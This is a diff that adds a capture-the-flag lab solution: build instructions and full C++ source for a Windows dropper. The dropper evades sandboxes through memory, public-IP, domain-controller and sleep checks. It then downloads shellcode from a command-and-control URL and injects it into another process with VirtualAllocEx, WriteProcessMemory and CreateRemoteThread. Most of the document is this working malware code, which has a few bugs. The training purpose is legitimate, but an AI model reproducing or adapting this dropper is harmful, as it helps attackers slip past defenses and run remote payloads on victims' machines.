@@ -273,7 +273,152 @@ int main()  {
 - If your dropeer meets these requirement specified above, the flag will be printed out to you.
 - Note: The sandbox evasion techiques can fail. The program analyzes the binary to see if the checks are implemented. The outboud device may not have internet access. - as long as the checks are implemented, the sandbox check should succeed.
 
+- **Code Compilation:**
+    - Open Visual Studio 2022 --> Create New Project --> Select Empty Project --> Give a Name to project.
+    - Once Project is opened, to the right side, you may see the `Solution Explorer`.
+    - At the very botton in the explorer, right-click on `Source Files` -> `Add` -> `New Item` -> select `C++ File (.cpp)`, name it, and paste the following implementation that satisfies all the sandbox evasion requirements:
+    - Go to Debug > Start without Debugging, and now it will start building and running the programm.
+    - Once its completed, try to switch to the `Folder view` in the `SOlution explorer`.
+    - here at <project_path>\x64\Release\Project1.exe, you will find the compiled binary.
 
+- Once you find the compiled binary, lets the verify it using the sandbox checker
+```powershell
+cd Desktop\Materials
+.\sandbox_checker.exe <project_path>\x64\Release\Project1.exe 
+# here you will find the flag.
+```
+
+```cpp
+#include <windows.h>
+#include <iostream>
+#include <lm.h>
+#include <urlmon.h>
+
+#pragma comment(lib, "urlmon.lib") // Links the required library
+#pragma comment(lib, "Netapi32.lib") // links the requried library
+using namespace std;
+
+BOOL memoryCheck() {
+    // declare the MEMORYSTATUSEX struct
+    MEMORYSTATUSEX memInfo;
+    // set the length of the struct to size of the struct
+    memInfo.dwLength = sizeof(memInfo);
+    // invoke the GlobalMemoryStatusEx API to get memory information
+    GlobalMemoryStatusEx(&memInfo);
+    // check if the system memory is grater than 1GB
+    if (memInfo.ullTotalPhys / 1024 / 1024 / 1024 >= 1.00) {
+        return TRUE;
+    }
+    else {
+        return FALSE;
+    }
+}
+
+BOOL checkIP() {
+    // declare the website that we would like to visit
+    const char* websiteURL = "https://ifconfig.me/ip";
+    //crate an internet stream to access the website
+    IStream* stream;
+    // create the string variable where we store the string data received.
+    string s;
+    // create a spce in memory where we will store our ip address
+    char buff[35];
+    unsigned long bytesRead;
+    // open an internet stream to the remote website
+    URLOpenBlockingStreamA(0, websiteURL, &stream, 0, 0);
+    // while data is being sent from the webserver , write it to memory
+    while (true) {
+        stream->Read(buff, 35, &bytesRead);
+        if (0U == bytesRead) {
+            break;
+        }
+        s.append(buff, bytesRead);
+    }
+    // compare if the string is equal to the targeted victim's IP, if true return true, else return false
+    if (s == "10.10.10.10") {
+        return true;
+    }
+    else {
+        return false;
+    }
+}
+
+BOOL isDomainController() {
+    // creat a long pointer to wide string for our dc Name in live in
+    LPCWSTR dcName;
+    // query the NetGEtDCName win32 api for the domain controller 
+    NetGetDCName(NULL, NULL, (LPBYTE*)&dcName);
+    // convert the DCName from a wide string to a string
+    wstring ws(dcName);
+    string dcNewName(ws.begin(), ws.end());
+    // search if the UNC path is referenced in the dcNewName variable.
+    if (dcNewName.find("\\\\") != string::npos) {
+        return TRUE;
+    }
+    else {
+        return FALSE;
+    }
+}
+
+
+int downloadAndExecute()
+{
+    HANDLE hProcess;
+    SIZE_T dwSize = 509; // 509 bytes
+    DWORD flAllocationType = MEM_COMMIT | MEM_RESERVE;
+    DWORD flProtect = PAGE_EXECUTE_READWRITE;
+    LPVOID memAddr;
+    SIZE_T bytesOut;
+    hProcess = OpenProcess(PROCESS_ALL_ACCESS, FALSE, 6336);
+    const char* c2URL = "http://192.168.137.71:8080/index.raw";
+    IStream* stream;
+    char buff[509];
+    unsigned long bytesRead;
+    string s;
+    URLOpenBlockingStreamA(0, c2URL, &stream, 0, 0);
+    while (true) {
+        stream->Read(buff, 509, &bytesRead);
+        if (0U == bytesRead) {
+            break;
+        }
+        s.append(buff, bytesRead);
+    }
+    memAddr = VirtualAllocEx(hProcess, NULL, dwSize, flAllocationType, flProtect);
+
+    WriteProcessMemory(hProcess, memAddr, buff, dwSize, &bytesOut);
+
+    CreateRemoteThread(hProcess, NULL, dwSize, (LPTHREAD_START_ROUTINE)memAddr, 0, 0, 0);
+    stream->Release();
+    return 0;
+}
+
+int sleep()
+{
+    Sleep(30000);
+    return 0;
+}
+
+int main() {
+    if (!memoryCheck()) {
+        cout << "HTT/417 - I'm a TeaPot!";
+        exit;
+    }
+    if (!checkIP()) {
+        cout << "HTTP/418 - I'm a Teapot!";
+        exit;
+    }
+    if (!isDomainController()) {
+        cout << "HTTP/419 - I'm a Teapot!";
+        exit;
+    }
+    if (!sleep()) {
+        cout << "HTTP/420 - I'm a Teapot!";
+        exit;
+    }
+    downloadAndExecute();
+    return 0;
+}
+```
 
 
 
